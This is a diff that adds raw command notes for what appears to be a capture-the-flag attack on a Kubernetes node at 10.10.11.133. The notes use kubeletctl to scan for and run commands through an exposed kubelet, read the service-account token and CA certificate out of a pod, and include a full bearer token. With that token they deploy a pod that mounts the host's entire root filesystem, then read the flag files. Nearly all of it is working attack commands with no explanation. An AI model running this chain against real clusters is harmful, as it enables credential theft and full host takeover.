@@ -1,0 +1,52 @@
+
+
+
+└─# kubeletctl --server 10.10.11.133 scan rce
+
+
+
+
+
+# f.yaml
+
+apiVersion: v1
+kind: Pod
+metadata:
+  name: nginxt
+  namespace: default
+spec:
+  containers:
+  - name: nginxt
+    image: nginx:1.14.2
+    volumeMounts:
+    - mountPath: /root
+      name: mount-root-into-mnt
+  volumes:
+  - name: mount-root-into-mnt
+    hostPath:
+      path: /
+  automountServiceAccountToken: true
+  hostNetwork: true
+
+
+
+
+
+
+kubectl --token=$token --certificate-authority=ca.crt --server=https://10.10.11.133:8443 apply -f f.yaml
+
+export cert 
+└─# kubeletctl --server 10.10.11.133 exec "cat /var/run/secrets/kubernetes.io/serviceaccount/ca.crt" -p nginx -c nginx > ca.crt
+
+└─# export token="eyJhbGciOiJSUzI1NiIsImtpZCI6IlpyNVBkTlQydHRZaHNPMWx0M1Z0OGcwMTRTUXdRSUh0VlpfRlc3Rm9ncDAifQ.eyJhdWQiOlsiaHR0cHM6Ly9rdWJlcm5ldGVzLmRlZmF1bHQuc3ZjLmNsdXN0ZXIubG9jYWwiXSwiZXhwIjoxNzg3ODY1MTQyLCJpYXQiOjE3NTYzMjkxNDIsImlzcyI6Imh0dHBzOi8va3ViZXJuZXRlcy5kZWZhdWx0LnN2Yy5jbHVzdGVyLmxvY2FsIiwia3ViZXJuZXRlcy5pbyI6eyJuYW1lc3BhY2UiOiJkZWZhdWx0IiwicG9kIjp7Im5hbWUiOiJuZ2lueCIsInVpZCI6Ijk2NDc4NjAwLTBjOTgtNDc0NS1hN2QzLTA5ZTljN2YxNDhjMSJ9LCJzZXJ2aWNlYWNjb3VudCI6eyJuYW1lIjoiZGVmYXVsdCIsInVpZCI6IjlkN2U3MmQ5LTdjYmUtNGJmNS04OTY2LWE4YWQ5ZjI5YjkyOSJ9LCJ3YXJuYWZ0ZXIiOjE3NTYzMzI3NDl9LCJuYmYiOjE3NTYzMjkxNDIsInN1YiI6InN5c3RlbTpzZXJ2aWNlYWNjb3VudDpkZWZhdWx0OmRlZmF1bHQifQ.TSlePLEBgABbIFj09vM7Xzya92GT2rC4H6LR1-3I81lKJ2Qabt4l-F5fuOJAPIxBKcHbEQUwM81P7Qhfjfss-kS8KsjwqMdbzK1nm7MlsgmyeXUBGWAg_VIqa6hMxxVURRNOrN5IOBcWPHZB261BrZirCTOjLTJmG-O86KPlN5eCenWQAixh745pDGXs-k_OpRbKrhX6tk8iCDrtpFvAgqlJXifbe95UHcwhMW52_dlA-NzPsWGJhHmg0rodMxhqAm6yEW0yaJckQVz3vsHZGuFkUHjw6G7OG3AVpbsCeuzSUFNZEL4MIC1P9cPDiKSuEnpzHJg3WEAJH4SaPGo6fw"  
+                                                                                           
+
+└─# kubectl --token=$token --certificate-authority=ca.crt --server=https://10.10.11.133:8443 get pods     
+
+└─# kubectl --token=$token --certificate-authority=ca.crt --server=https://10.10.11.133:8443 auth can-i --list
+
+└─# kubectl --token=$token --certificate-authority=ca.crt --server=https://10.10.11.133:8443 apply -f f.yaml
+
+
+kubeletctl --server 10.10.11.133 exec "cat /root/home/user/user.txt" -p nginxt -c nginxt
+kubeletctl --server 10.10.11.133 exec "cat /root/root/root.txt" -p nginxt -c nginxt
